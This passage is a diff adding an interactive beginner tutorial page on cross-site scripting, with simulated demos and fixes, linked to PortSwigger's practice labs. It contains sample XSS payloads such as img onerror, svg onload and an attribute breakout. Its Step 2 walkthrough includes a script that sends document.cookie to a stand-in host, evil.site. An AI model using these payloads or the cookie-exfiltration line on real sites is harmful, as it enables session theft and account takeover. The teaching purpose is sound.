+      <p class="hero-p">Never built a website before? Start here. Step 1 shows what HTML tags and JavaScript are, Steps 2 to 7 explain XSS with live demos, and Step 8 gets you into all 30 PortSwigger labs.</p>
+
+      <div class="term" aria-hidden="true">
+        <div class="term-bar">
+          <span class="term-dots"><i></i><i></i><i></i></span>
+          <span>webpage.html — watch plain text turn into live code</span>
+        </div>
+        <div class="term-body">
+          <span class="tag">&lt;p&gt;</span>Welcome, <span class="in" id="ht"></span><span class="caret"></span><span class="tag">&lt;/p&gt;</span>
+        </div>
+      </div>
+
+      <div class="hero-foot">
+        <a class="btn primary" href="#s1">Start Step 1 &darr;</a>
+        <p class="by">Made by <a href="https://in.linkedin.com/in/ashwin-vadakkeel" target="_blank" rel="noopener">Ashwin Vadakkeel</a> (aka hermit)</p>
+      </div>
+    </header>
+
+    <!-- STEP 1 -->
+    <section id="s1" class="sec-reveal">
+      <div class="sec-head">
+        <span class="step-pill">Step 1 of 8</span>
+        <h2>First: what are HTML tags &amp; JavaScript?</h2>
+        <p>Think of a webpage like a <b>movie script</b>. Normal words are the <b>dialogue</b> shown on screen. Words inside <code>&lt; &gt;</code> angle brackets are <b>HTML tags</b>—secret instructions your browser hides and obeys.</p>
+      </div>
+
+      <div class="grid-3">
+        <div class="mini-card">
+          <span class="tag-sm">1. Plain Words</span>
+          <b>Normal Text</b>
+          <p>Anything outside <code>&lt; &gt;</code> (like <code>Hello Ashwin</code>) is just printed on your screen.</p>
+        </div>
+        <div class="mini-card">
+          <span class="tag-sm em">2. HTML Tags &lt; &gt;</span>
+          <b>Design &amp; Triggers</b>
+          <p><code>&lt;b&gt;Hi&lt;/b&gt;</code> makes text <b>bold</b>. Inside a tag, <code>onerror="..."</code> is a trigger that runs code if something fails.</p>
+        </div>
+        <div class="mini-card">
+          <span class="tag-sm rd">3. &lt;script&gt; (JS)</span>
+          <b>Live Code</b>
+          <p>Anything inside <code>&lt;script&gt;...&lt;/script&gt;</code> is <b>JavaScript</b>—real code that runs automatically in your browser.</p>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-label">
+          <p class="try">Try it: tap a button to see how your browser splits Tags vs. Text</p>
+        </div>
+        <label class="field">
+          <span>Raw text sent to your browser</span>
+          <input type="text" id="tag-in" autocomplete="off" autocapitalize="none" spellcheck="false" enterkeyhint="done" value="Hello <b>Ashwin</b>!">
+        </label>
+        <div class="row" id="tag-presets" style="margin-top:12px">
+          <button type="button" data-t="Hello Ashwin!">1. Normal words</button>
+          <button type="button" class="on" data-t="Hello <b>Ashwin</b>!">2. Bold &lt;b&gt;</button>
+          <button type="button" class="alt" data-t="Hi <button>Click me</button>">3. Button</button>
+          <button type="button" class="alt" data-t="<img src=x onerror=alert('Boom!')>">4. Image trigger</button>
+          <button type="button" class="alt" data-t="<script>alert('JS ran!')</script>">5. &lt;script&gt; code</button>
+        </div>
+
+        <div class="xray-box">
+          <div class="xray-beam" id="xray-beam"></div>
+          <div class="xray-head">
+            <span>Browser Tag X-Ray</span>
+            <div class="xray-legend">
+              <span><i style="background:var(--border-hi)"></i>Text</span>
+              <span><i style="background:var(--sky)"></i>Tag</span>
+              <span><i style="background:var(--amber)"></i>Trigger</span>
+              <span><i style="background:var(--red)"></i>JS Script</span>
+            </div>
+          </div>
+          <div class="tokens" id="xray-tokens"></div>
+          <div class="xray-stage" id="xray-stage" aria-live="polite"></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- STEP 2 -->
+    <section id="s2" class="sec-reveal">
+      <div class="sec-head">
+        <span class="step-pill">Step 2 of 8</span>
+        <h2>What is XSS? (Cross-Site Scripting)</h2>
+        <p><b>XSS</b> happens when a website takes text typed by a user and pastes it straight into the webpage <b>without locking the <code>&lt; &gt;</code> brackets</b>. Your browser mistakes the attacker’s typed text for real website code and runs it.</p>
+      </div>
+
+      <div class="simple-box">
+        <div><b>The “Locked Room” rule:</b> Browsers keep every website in its own locked room so <code>evil.com</code> cannot touch <code>mybank.com</code>. <b>XSS breaks that rule from the inside:</b> because the attacker’s script runs <i>inside</i> <code>mybank.com</code>, the browser trusts it completely!</div>
+      </div>
+
+      <div class="card" id="flow-card" tabindex="-1">
+        <div class="flow-wrap">
+          <div class="packet-track" aria-hidden="true">
+            <div class="packet-line"></div>
+            <div class="packet-dot" id="pkt-dot">&lt;script&gt;</div>
+          </div>
+          <div class="flow" id="flow">
+            <button type="button" data-node="0">Ashwin (Attacker)<small>types &lt;script&gt; in a box</small></button>
+            <button type="button" data-node="1">Vulnerable Website<small>forgets to lock &lt; &gt;</small></button>
+            <button type="button" data-node="2">Ajith’s Browser<small>trusts &amp; runs the script</small></button>
+          </div>
+        </div>
+        <div class="q" id="fq" aria-live="polite"></div>
+        <div class="flow-foot">
+          <div class="row">
+            <button type="button" class="alt" id="fb">&larr; Back</button>
+            <button type="button" class="primary" id="fn">Next &rarr;</button>
+          </div>
+          <div class="dots" id="fdots" aria-hidden="true"></div>
+        </div>
+      </div>
+
+      <h3>What can XSS actually steal?</h3>
+      <p>Labs use a harmless popup (<code>alert(1)</code>) just to prove code ran. In real life, XSS lets an attacker:</p>
+      <div class="grid-3">
+        <div class="mini-card">
+          <span class="tag-sm rd">1. Session Cookie</span>
+          <b>Steal Login Wristband</b>
+          <p>After login, your browser holds a secret cookie. XSS reads <code>document.cookie</code> so Ashwin can enter Ajith’s account without a password.</p>
+        </div>
+        <div class="mini-card">
+          <span class="tag-sm am">2. Autofill Trap</span>
+          <b>Steal Saved Passwords</b>
+          <p>XSS draws a hidden login form so Chrome/Safari auto-fills Sonu’s saved password, then sends it to the attacker.</p>
+        </div>
+        <div class="mini-card">
+          <span class="tag-sm">3. Impersonation</span>
+          <b>Click Buttons as You</b>
+          <p>XSS can silently change Akhil’s account email or transfer money using his active browser session.</p>
+        </div>
+      </div>
+    </section>
+
+    <!-- STEP 3 -->
+    <section id="s3" class="sec-reveal">
+      <div class="sec-head">
+        <span class="step-pill">Step 3 of 8</span>
+        <h2>The 3 types of XSS</h2>
+        <p>Every XSS bug is one of three types, depending on <b>how the attacker’s code reaches the victim</b>:</p>
+      </div>
+
+      <div class="grid-3">
+        <div class="mini-card">
+          <span class="tag-sm em">1. Reflected XSS</span>
+          <b>The Boomerang Link</b>
+          <p>Your script hides in a link (<code>?q=&lt;script&gt;...</code>). The site bounces it back on screen—so you send that link to Ajith to click.</p>
+        </div>
+        <div class="mini-card">
+          <span class="tag-sm">2. Stored XSS</span>
+          <b>The Public Sticky Note</b>
+          <p>The site saves your comment in its database. Every friend (Sonu, Ashim, Akhil, Hisham) who opens that page runs your script automatically.</p>
+        </div>
+        <div class="mini-card">
+          <span class="tag-sm am">3. DOM-Based XSS</span>
+          <b>A Browser-Only Mistake</b>
+          <p>The server isn’t involved. JavaScript already on the webpage reads the URL bar and pastes it straight onto the page as HTML.</p>
+        </div>
+      </div>
+
+      <div class="tw">
+        <table>
+          <tr><th>Type</th><th>Saved in Database?</th><th>Hits Server?</th><th>How Victim Gets Hit</th></tr>
+          <tr><td><b>Reflected</b></td><td>No</td><td>Yes</td><td>Clicks a crafted link</td></tr>
+          <tr><td><b>Stored</b></td><td>Yes</td><td>Yes</td><td>Simply visits the page</td></tr>
+          <tr><td><b>DOM-Based</b></td><td>No</td><td>Often no (<code>#hash</code>)</td><td>Clicks a link; page’s own JS breaks</td></tr>
+        </table>
+      </div>
+
+      <div class="card" id="demo">
+        <div class="card-label">
+          <p class="try">Try it: test Reflected &amp; Stored XSS live</p>
+          <div class="seg cols-2" id="xss-mode" role="group" aria-label="XSS mode">
+            <button type="button" class="on" data-mode="reflected">Reflected (Search)</button>
+            <button type="button" data-mode="stored">Stored (Comment)</button>
+          </div>
+        </div>
+
+        <label class="field">
+          <span id="inp-label">Search box input (?q=)</span>
+          <input type="text" id="xi" autocomplete="off" autocapitalize="none" spellcheck="false" enterkeyhint="done" value="ashwin">
+        </label>
+
+        <div class="row presets" style="margin-top:12px">
+          <button type="button" data-v="ashwin">Normal word</button>
+          <button type="button" class="alt" data-v="<script>alert('XSS by Ashwin')</script>">&lt;script&gt; tag</button>
+          <button type="button" class="alt" data-v="<img src=x onerror=alert('Hacked')>">&lt;img onerror&gt;</button>
+          <button type="button" class="alt" data-v="<svg onload=alert(document.domain)>">&lt;svg onload&gt;</button>
+        </div>
+
+        <div class="q" id="q-html"></div>
+
+        <div class="browser-box" aria-live="polite">
+          <div class="browser-bar">
+            <span class="browser-pill">Victim Browser Preview</span>
+            <span id="b-url">https://shop.example.com/search?q=ashwin</span>
+          </div>
+          <div class="browser-body" id="b-render"></div>
+        </div>
+
+        <div class="res" id="r-xss" role="status"></div>
+
+        <label class="tog">
+          <span class="tog-text">
+            Turn on the fix (lock the &lt; and &gt; brackets)
+            <small>Turns &lt; into &amp;lt; so the browser prints harmless text instead of running code</small>
+          </span>
+          <input type="checkbox" id="sec">
+        </label>
+
+        <details class="be" open>
+          <summary>Step-by-step trace <span>(behind the scenes)</span></summary>
+          <div class="pipe" id="be-xss"></div>
+        </details>
+      </div>
+    </section>
+
+    <!-- STEP 4 -->
+    <section id="s4" class="sec-reveal">
+      <div class="sec-head">
+        <span class="step-pill">Step 4 of 8</span>
+        <h2>Where does your text land? (Contexts)</h2>
+        <p>Sometimes <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> won’t run right away because your text is trapped inside quotes <code>"..."</code> or inside existing code. First <b>close the quote or tag</b> around your text to escape. Tap each spot:</p>
+      </div>
+
+      <div class="card">
+        <div class="card-label">
+          <p class="try">Try it: tap where your input lands</p>
+          <div class="tabs" id="ctx-tabs" role="group" aria-label="XSS contexts">
+            <button type="button" class="on" data-ctx="html">1. Open Page</button>
+            <button type="button" class="alt" data-ctx="attr">2. Text Box ("...")</button>
+            <button type="button" class="alt" data-ctx="href">3. Link (href)</button>
+            <button type="button" class="alt" data-ctx="js">4. JS String ('...')</button>
+            <button type="button" class="alt" data-ctx="esc">5. Escaped (\')</button>
+          </div>
+        </div>
+        <div id="ctx-view"></div>
+      </div>
+    </section>
+
+    <!-- STEP 5 -->
+    <section id="s5" class="sec-reveal">
+      <div class="sec-head">
+        <span class="step-pill">Step 5 of 8</span>
+        <h2>DOM XSS: The Water Pipe (Sources &amp; Sinks)</h2>
+        <p>Your browser keeps a live copy of the webpage in memory called the <b>DOM</b>. Think of <b>DOM XSS</b> like a pipe: if user text enters at a <b>Source</b> (tap) and flows into a dangerous <b>Sink</b> (machine), JavaScript runs.</p>
+      </div>
+
+      <div class="url-bar" aria-label="Parts of a URL">
+        <div class="url-seg"><small>Website</small><code>https://shop.com</code></div>
+        <div class="url-seg"><small>Page Path</small><code>/products</code></div>
+        <div class="url-seg hi"><small>location.search (Source)</small><code>?q=ashwin</code></div>
+        <div class="url-seg hi-sky"><small>location.hash (Browser-only)</small><code>#section1</code></div>
+      </div>
+      <p style="font-size:14px;color:var(--mut)"><b>Tip:</b> Anything after <code>#</code> (<code>location.hash</code>) is <b>never sent to the server</b>—only JavaScript inside the browser can read it.</p>
+
+      <div class="card">
+        <div class="card-label">
+          <p class="try">Try it: tap a common DOM XSS sink from the labs</p>
+          <div class="tabs" id="dom-tabs" role="group" aria-label="DOM XSS sinks">
+            <button type="button" class="on" data-dom="inner">1. innerHTML</button>
+            <button type="button" class="alt" data-dom="docwrite">2. document.write()</button>
+            <button type="button" class="alt" data-dom="jquery">3. jQuery $() &amp; href</button>
+          </div>
+        </div>
+        <div id="dom-view"></div>
+      </div>
+    </section>
+
+    <!-- STEP 6 -->
+    <section id="s6" class="sec-reveal">
+      <div class="sec-head">
+        <span class="step-pill">Step 6 of 8</span>
+        <h2>How developers fix XSS</h2>
+        <p>Think of a <b>college notice board</b>. The fix is making sure anything a student writes is shown strictly as <b>plain ink on paper</b>—never obeyed as an official order.</p>
+      </div>
+
+      <div class="card">
+        <div class="card-label">
+          <p class="try">The college notice board analogy</p>
+        </div>
+        <div class="split even" style="margin-top:0">
+          <div class="cmp-card danger">
+            <span class="cmp-tag">Unsafe way</span>
+            <p>The warden pins your slip straight onto the board and automatically obeys any <code>[OFFICIAL ORDER]</code> box written on it:</p>
+            <div class="cmp-quote">"Hi from Ashwin [OFFICIAL ORDER: Send Ajith, Sonu &amp; Akhil's hostel refund to Ashim &amp; Hisham]"</div>
+            <p class="cmp-foot">Every student who reads the board triggers the hidden command.</p>
+          </div>
+
+          <div class="cmp-card safe">
+            <span class="cmp-tag">Safe way</span>
+            <p>The warden locks special symbols (turning <code>&lt;</code> into <code>&amp;lt;</code>) or puts the note behind plain-text glass (<code>textContent</code>):</p>
+            <div class="cmp-quote">"Hi from Ashwin [OFFICIAL ORDER: Send Ajith, Sonu &amp; Akhil's hostel refund to Ashim &amp; Hisham]"</div>
+            <p class="cmp-foot">Everyone sees the literal text on screen—nothing runs as code.</p>
+          </div>
+        </div>
+
+        <h3 style="margin-top:24px">In code</h3>
+        <div class="split even" style="margin-top:0">
+          <div class="cmp-card danger">
+            <span class="cmp-tag">Unsafe — treats text as HTML tags</span>
+            <p>Putting user text into <code>innerHTML</code> lets the browser run <code>&lt;img onerror&gt;</code> or <code>&lt;svg onload&gt;</code>.</p>
+            <div class="q danger"><small>Vulnerable JavaScript</small>box.innerHTML = "Hello, " + userInput;</div>
+          </div>
+
+          <div class="cmp-card safe">
+            <span class="cmp-tag">Safe — plain text + cookie lock</span>
+            <p>Use <code>textContent</code>, HTML-encode <code>&lt; &gt; &quot; &#39;</code> on the server, set <code>HttpOnly</code> on cookies, and add a <b>CSP</b> header.</p>
+            <div class="q safe"><small>Safe JavaScript</small>box.textContent = "Hello, " + userInput;</div>
+          </div>
+        </div>
+
+        <div class="row" style="margin-top:16px">
+          <button type="button" class="alt" id="jump-fix">Test the fix in Step 3 &uarr;</button>
+        </div>
+      </div>
+    </section>
+
+    <!-- STEP 7 -->
+    <section id="s7" class="sec-reveal">
+      <div class="sec-head">
+        <span class="step-pill">Step 7 of 8</span>
+        <h2>Lab tricks &amp; Burp Suite setup</h2>
+        <p>Learn the three tricks that solve almost every lab, then follow the 4-step Burp Suite workflow:</p>
+      </div>
+
+      <div class="card">
+        <div class="card-label">
+          <p class="try">Essential lab tricks: tap one</p>
+          <div class="tabs" id="tech-tabs" role="group" aria-label="XSS lab techniques">
+            <button type="button" class="on" data-tech="canary">1. Canary Test ("'&gt;&lt;)</button>
+            <button type="button" class="alt" data-tech="bypass">2. Blocked &lt;script&gt;</button>
+            <button type="button" class="alt" data-tech="exploit">3. Real Exploits</button>
+            <button type="button" class="alt" data-tech="csp">4. CSP Rulebook</button>
+          </div>
+        </div>
+        <div id="tech-view"></div>
+      </div>
+
+      <h3>The 4-step Burp Suite &amp; DOM Invader workflow</h3>
+      <div class="card">
+        <div class="flow cols-4">
+          <div class="flow-step"><b>1. Open Browser</b>Proxy &rarr; Intercept &rarr; Open Browser<small>Built-in browser with DOM Invader</small></div>
+          <div class="flow-step"><b>2. Send Canary</b>Type <code>ashwin99"'&gt;&lt;</code> in a box<small>Search <code>ashwin99</code> in HTTP history</small></div>
+          <div class="flow-step"><b>3. Check Symbols</b>Send to Repeater (<kbd>Ctrl+R</kbd>)<small>See which symbols survived raw</small></div>
+          <div class="flow-step"><b>4. DOM Invader</b>Enable DOM Invader in DevTools<small>Spots Sources &rarr; Sinks for you</small></div>
+        </div>
+      </div>
+
+      <div class="grid-2">
+        <div class="mini-card"><b>1. Free account</b><p>Sign up at the <a href="https://portswigger.net/web-security" target="_blank" rel="noopener">Web Security Academy</a>.</p></div>
+        <div class="mini-card"><b>2. Burp Suite</b><p>Install the free <a href="https://portswigger.net/burp/communitydownload" target="_blank" rel="noopener">Community Edition</a> (includes DOM Invader).</p></div>
+        <div class="mini-card"><b>3. Solve a lab</b><p>Click “Access the lab”, trigger <code>alert()</code> or the requested exploit, and watch the banner turn <b>Solved</b>.</p></div>
+        <div class="mini-card"><b>4. Cheat Sheet</b><p>Keep <a href="https://portswigger.net/web-security/cross-site-scripting/cheat-sheet" target="_blank" rel="noopener">PortSwigger’s XSS Cheat Sheet</a> open for tag/event payloads.</p></div>
+      </div>
+    </section>
+
+    <!-- STEP 8 -->
+    <section id="s8" class="sec-reveal">
+      <div class="sec-head">
+        <span class="step-pill">Step 8 of 8</span>
+        <h2>Quick check &amp; your 30 XSS labs</h2>
+        <p>Five quick questions to lock in what you learned, followed by the full PortSwigger lab checklist.</p>
+      </div>
+
+      <div class="card" id="quiz"></div>
+      <div class="res nt quiz-foot" aria-live="polite">
+        <span id="qs">0 of 5 answered</span>
+        <button type="button" class="alt" id="qreset" style="display:none;min-height:36px;padding:4px 12px;font-size:13px">Retake quiz</button>
+      </div>
+
+      <div class="card" style="margin-top:24px">
+        <a class="btn primary" href="https://portswigger.net/web-security/all-labs#cross-site-scripting" target="_blank" rel="noopener">Open all 30 XSS labs on PortSwigger &nearr;</a>
+        <div class="labs-head">
+          <b id="pt">0 of 30 done</b>
+          <button type="button" class="alt" id="rs" style="min-height:34px;padding:4px 12px;font-size:13px">Reset progress</button>
+        </div>
+        <div class="bar" style="margin-bottom:14px"><i id="pb"></i></div>
+        <div id="labs"></div>
+      </div>
+
+      <p class="m" style="font-size:12.5px;color:var(--mut);margin-top:12px">Only test systems you own or have written permission to test.</p>
+    </section>
+  </main>
+</div>
+
+<footer>
+  <p style="color:var(--tx);font-weight:600">Made by Ashwin Vadakkeel (aka hermit)</p>
+  <p><a href="https://in.linkedin.com/in/ashwin-vadakkeel" target="_blank" rel="noopener">Connect on LinkedIn</a></p>
+  <p style="font-size:12.5px">All interactive XSS sandboxes run safely in simulation mode.</p>
+</footer>
+
+<script>
+const $=s=>document.querySelector(s),$$=s=>[...document.querySelectorAll(s)];
+const esc=s=>String(s).replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+
+function pipe(id,st){
+  $(id).innerHTML=st.map((x,i)=>'<div class="st"><b class="lb"><i>'+(i+1)+'</i>'+x[0]+'</b><div class="'+(x[2]||'q')+'">'+x[1]+'</div></div>').join('');
+}
+
+/* Step 1: Browser Tag X-Ray */
+function runTagXray(animate=true){
+  const raw=$('#tag-in').value;
+  $$('#tag-presets button').forEach(b=>b.classList.toggle('on',b.dataset.t===raw));
+
+  if(animate){
+    const beam=$('#xray-beam');
+    beam.classList.remove('sweep');
+    void beam.offsetWidth;
+    beam.classList.add('sweep');
+  }
+
+  const parts=raw.split(/(<[^>]*>)/g).filter(Boolean);
+  let hasScript=false,hasEvt=false,hasTag=false;
+  const tokens=[];
+  parts.forEach(part=>{
+    const isScriptTag=/^<\/?\s*script\b/i.test(part);
+    const evtMatch=part.match(/^<([a-z0-9-]+)\b([^>]*?)\s(\bon[a-z]+\s*=\s*[^>]+?)(\/?)>$/i);
+    if(isScriptTag){
+      hasScript=true;
+      tokens.push({cls:'script-tok',lbl:'JS Script',txt:part});
+    }else if(evtMatch){
+      hasEvt=true;
+      tokens.push({cls:'tag-tok',lbl:'Tag',txt:'<'+evtMatch[1]+evtMatch[2]});
+      tokens.push({cls:'evt-tok',lbl:'Event Trigger',txt:evtMatch[3]+evtMatch[4]+'>'});
+    }else if(/^<[^>]+>$/.test(part)){
+      hasTag=true;
+      tokens.push({cls:'tag-tok',lbl:'HTML Tag',txt:part});
+    }else{
+      tokens.push({cls:'txt',lbl:'Plain Words',txt:part});
+    }
+  });
+
+  $('#xray-tokens').innerHTML=tokens.map((tk,idx)=>
+    '<span class="tok '+tk.cls+'" style="animation-delay:'+(idx*45)+'ms"><small>'+tk.lbl+'</small>'+esc(tk.txt)+'</span>'
+  ).join('')||'<span style="color:var(--mut);font-size:13.5px">Type some words or &lt; &gt; tags above...</span>';
+
+  const stage=$('#xray-stage');
+  if(!raw.trim()){
+    stage.innerHTML='<span style="color:var(--mut)">Nothing on screen yet.</span>';
+    return;
+  }
+  if(hasScript||hasEvt){
+    stage.innerHTML=
+      '<span><b style="color:var(--red)">Browser action:</b> '+(hasEvt?'Image failed &rarr; <code>onerror</code> ran JavaScript automatically!':'Ran JavaScript inside <code>&lt;script&gt;</code> automatically!')+'</span>'+
+      '<span class="badge hi" style="color:var(--red);border-color:var(--red);background:var(--red-bg)">&#9888; XSS Risk</span>';
+  }else if(hasTag){
+    const safePreview=raw
+      .replace(/</g,'&lt;').replace(/>/g,'&gt;')
+      .replace(/&lt;(\/?(b|i|u|strong|em))&gt;/gi,'<$1>')
+      .replace(/&lt;button&gt;([\s\S]*?)&lt;\/button&gt;/gi,'<button type="button" class="demo-btn" onclick="this.textContent=\'Clicked!\'">$1</button>');
+    stage.innerHTML=
+      '<span><b style="color:var(--sky)">On screen:</b> '+safePreview+'</span>'+
+      '<span class="badge">Brackets hidden, tag obeyed</span>';
+  }else{
+    stage.innerHTML=
+      '<span><b style="color:var(--em)">On screen:</b> '+esc(raw)+'</span>'+
+      '<span class="badge">100% Plain Words</span>';
+  }
+}
+$('#tag-in').oninput=()=>runTagXray(false);
+$$('#tag-presets button').forEach(b=>b.onclick=()=>{$('#tag-in').value=b.dataset.t;runTagXray(true)});
+runTagXray(false);
+
+/* Step 2: Interactive Attack Flow */
+const F=[
+  [0,'0%','Ashwin finds a search box or comment field that does not lock <code>&lt;</code> and <code>&gt;</code>, and types <code>&lt;script&gt;fetch(\'https://evil.site/?c=\'+document.cookie)&lt;/script&gt;</code>.'],
+  [1,'50%','The website puts Ashwin’s raw text straight into its webpage—either right away (<b>Reflected</b>) or saved in the database (<b>Stored</b>).'],
+  [2,'100%','Ajith or Sonu opens the page. Their browser sees <code>&lt;script&gt;...&lt;/script&gt;</code> as real website code and runs it automatically.'],
+  [2,'100%','Because the code runs inside Ajith’s locked room, it can read his secret login cookie or click buttons pretending to be him.']
+];
+let fi=0;
+$('#fdots').innerHTML=F.map(()=>'<i></i>').join('');
+function fl(){
+  $$('#flow button').forEach((d,i)=>d.classList.toggle('on',i===F[fi][0]));
+  $$('#fdots i').forEach((d,i)=>d.classList.toggle('on',i===fi));
+  $('#pkt-dot').style.left=F[fi][1];
+  $('#pkt-dot').style.background=F[fi][0]===2?'var(--red)':'var(--em)';
+  $('#pkt-dot').style.boxShadow=F[fi][0]===2?'0 0 14px var(--red)':'0 0 14px var(--em)';
+  $('#fq').innerHTML='<small>Step '+(fi+1)+' of '+F.length+'</small>'+F[fi][2];
+  $('#fb').disabled=!fi;
+  $('#fn').disabled=fi===F.length-1;
+}
+$('#fn').onclick=()=>{if(fi<F.length-1){fi++;fl()}};
+$('#fb').onclick=()=>{if(fi>0){fi--;fl()}};
+$$('#flow button').forEach(b=>b.onclick=()=>{
+  const n=+b.dataset.node;
+  const next=F.findIndex((x,i)=>x[0]===n&&i>fi);
+  fi=next>=0?next:F.findIndex(x=>x[0]===n);
+  fl();
+});
+$('#flow-card').onkeydown=e=>{
+  if(e.key==='ArrowRight'&&fi<F.length-1){fi++;fl()}
+  else if(e.key==='ArrowLeft'&&fi>0){fi--;fl()}
+};
+fl();
+
+/* Step 3: Live Reflected & Stored XSS Sandbox */
+let xMode='reflected';
+function detectXSS(raw){
+  const s=raw.trim();
+  const mScript=s.match(/<script\b[^>]*>([\s\S]*?)<\/script>/i);
+  if(mScript)return{hit:1,vec:'<script> tag',code:mScript[1].trim()||'alert(1)'};
+  const mEvt=s.match(/<([a-z0-9-]+)\b[^>]*?\bon([a-z]+)\s*=\s*(?:"([^"]*)"|'([^']*)'|([^\s>]+))/i);
+  if(mEvt)return{hit:1,vec:'<'+mEvt[1]+'> with on'+mEvt[2]+' trigger',code:(mEvt[3]||mEvt[4]||mEvt[5]||'alert(1)').trim()};
+  const mJsUrl=s.match(/href\s*=\s*(?:"|')?\s*javascript:([^"'>\s]+)/i);
+  if(mJsUrl)return{hit:1,vec:'javascript: link',code:mJsUrl[1]};
+  if(/<[a-z!/]/i.test(s))return{hit:0,htmlOnly:1,vec:'HTML tag',code:''};
+  return{hit:0,htmlOnly:0,vec:'',code:''};
+}
+function extractAlertMsg(code){
+  const m=code.match(/(?:alert|prompt|print)\s*\(\s*(?:['"`]([^'"`]*)['"`]|([^)]*))\s*\)/i);
+  if(!m)return code||'1';
+  if(m[1]!==undefined)return m[1];
+  if(/document\.domain/i.test(m[2]))return 'shop.example.com';
+  if(/document\.cookie/i.test(m[2]))return 'session=ashwin_tok_94a7f';
+  return m[2]||'1';
+}
+function runXSS(){
+  const raw=$('#xi').value,safe=$('#sec').checked;
+  const outHtml=safe?esc(raw):raw;
+  const det=safe?{hit:0,htmlOnly:0}:detectXSS(raw);
+
+  $$('#demo .presets button').forEach(b=>b.classList.toggle('on',b.dataset.v===raw));
+  $('#q-html').classList.toggle('safe',safe);
+
+  if(xMode==='reflected'){
+    $('#inp-label').textContent='Search box input (?q=)';
+    $('#b-url').textContent='https://shop.example.com/search?q='+encodeURIComponent(raw);
+    $('#q-html').innerHTML=
+      '<small>'+(safe?'With the fix: < and > are locked into &amp;lt; and &amp;gt;':'Webpage HTML sent back (green = your typed text)')+'</small>'+
+      '<span class="tag">&lt;div class="results"&gt;</span>\n  <span class="tag">&lt;h3&gt;</span>Showing results for: <span class="in">'+esc(outHtml)+'</span><span class="tag">&lt;/h3&gt;</span>\n<span class="tag">&lt;/div&gt;</span>';
+  }else{
+    $('#inp-label').textContent='Blog comment posted by Ashwin (saved in database)';
+    $('#b-url').textContent='https://shop.example.com/post?id=42#comments';
+    $('#q-html').innerHTML=
+      '<small>'+(safe?'With the fix: saved text is locked before showing to visitors':'Webpage HTML shown to every visitor (Ajith, Sonu, Ashim, Akhil, Hisham)')+'</small>'+
+      '<span class="tag">&lt;ul class="comments"&gt;</span>\n  <span class="tag">&lt;li&gt;</span>Ajith: Great post!<span class="tag">&lt;/li&gt;</span>\n  <span class="tag">&lt;li&gt;</span>Ashwin: <span class="in">'+esc(outHtml)+'</span><span class="tag">&lt;/li&gt;</span>\n<span class="tag">&lt;/ul&gt;</span>';
+  }
+
+  let render='';
+  if(det.hit){
+    render+='<div class="alert-sim"><span>&#9888; Popup Fired ('+esc(det.vec)+') &rarr; '+esc(extractAlertMsg(det.code))+'</span><span class="badge hi" style="color:var(--red);border-color:var(--red);background:#0006">XSS Worked!</span></div>';
+  }
+  const displayTxt=safe?raw:(det.hit?'[Hidden tag ran JavaScript in the background!]':raw.replace(/<[^>]*>/g,'')||'(empty)');
+  if(xMode==='reflected'){
+    render+='<div class="comment-item active"><div class="comment-meta">Search Result on Screen</div>Showing results for: <b>'+esc(displayTxt)+'</b></div>';
+  }else{
+    render+=
+      '<div class="comment-item"><div class="comment-meta">Ajith &middot; 5 mins ago</div>Great write-up! Thanks for sharing.</div>'+
+      '<div class="comment-item active"><div class="comment-meta">Ashwin &middot; Just now (Saved in DB)</div>'+esc(displayTxt)+'</div>';
+  }
+  $('#b-render').innerHTML=render;
+
+  const res=$('#r-xss');
+  if(safe){
+    res.className='res ok';
+    res.textContent='Safe! Because < and > were turned into &lt; and &gt;, the browser printed your exact letters as harmless text.';
+  }else if(det.hit){
+    res.className='res bad';
+    res.textContent=(xMode==='stored'?'Stored XSS worked! ':'Reflected XSS worked! ')+'The browser obeyed '+det.vec+' and ran JavaScript inside the victim’s tab.';
+  }else if(det.htmlOnly){
+    res.className='res nt';
+    res.textContent='You injected an HTML tag, but no JavaScript ran yet. Try adding onerror=alert(1) or using <script>.';
+  }else{
+    res.className='res nt';
+    res.textContent='Normal words shown safely. Tap one of the XSS payload buttons above to test.';
+  }
+
+  pipe('#be-xss',[
+    ['You send',xMode==='reflected'?'GET /search?q=<span class="in">'+esc(raw)+'</span>':'POST /comment → saved in DB: <span class="in">'+esc(raw)+'</span>'],
+    ['Server builds',safe?'Locks brackets: <span class="in">'+esc(outHtml)+'</span>':'Pastes your raw text straight into HTML: <span class="in">'+esc(raw)+'</span>',safe?'q safe':'q'],
+    ['Browser reads',safe?'Sees &amp;lt; and &amp;gt; — creates NO new tags.':'Sees raw &lt; and &gt; brackets — treats them as live tags.',safe?'res ok':det.hit?'res bad':'res nt'],
+    ['Result',safe?'Safe: printed as plain words.':det.hit?'Hacked: JavaScript runs inside the victim’s browser!':'No code ran.',safe?'res ok':det.hit?'res bad':'res nt']
+  ]);
+}
+$$('#xss-mode button').forEach(b=>b.onclick=()=>{
+  $$('#xss-mode button').forEach(x=>x.classList.remove('on'));
+  b.classList.add('on');
+  xMode=b.dataset.mode;
+  runXSS();
+});
+$('#xi').oninput=$('#sec').onchange=runXSS;
+$$('#demo .presets button').forEach(b=>b.onclick=()=>{$('#xi').value=b.dataset.v;runXSS()});
+runXSS();
+
+/* Step 4: XSS Contexts Switcher */
+const CTXS={
+  html:{
+    desc:"<b>Open space:</b> Your text sits between two normal tags with <code>&lt;</code> <code>&gt;</code> unlocked.",
+    code:'<span class="tag">&lt;p&gt;</span>Welcome back, <span class="in">&lt;img src=x onerror=alert(1)&gt;</span><span class="tag">&lt;/p&gt;</span>',
+    tip:"Drop in any tag (<script>, <img onerror>, <svg onload>). <img src=x onerror=alert(1)> loads a fake image 'x' and triggers onerror immediately."
+  },
+  attr:{
+    desc:"<b>Inside a text box:</b> Your text sits inside <code>value=\"...\"</code>. Even if <code>&lt;</code> and <code>&gt;</code> are blocked, a quote <code>\"</code> steps out of <code>value</code>!",
+    code:'<span class="tag">&lt;input type="text" value="</span><span class="in">" autofocus onfocus=alert(1) x="</span><span class="tag">"&gt;</span>',
+    tip:"autofocus auto-selects the text box when the page loads, firing onfocus=alert(1) with zero clicks."
+  },
+  href:{
+    desc:"<b>Inside a link:</b> Your text goes straight into <code>href=\"...\"</code> (like a “Back” button or profile link).",
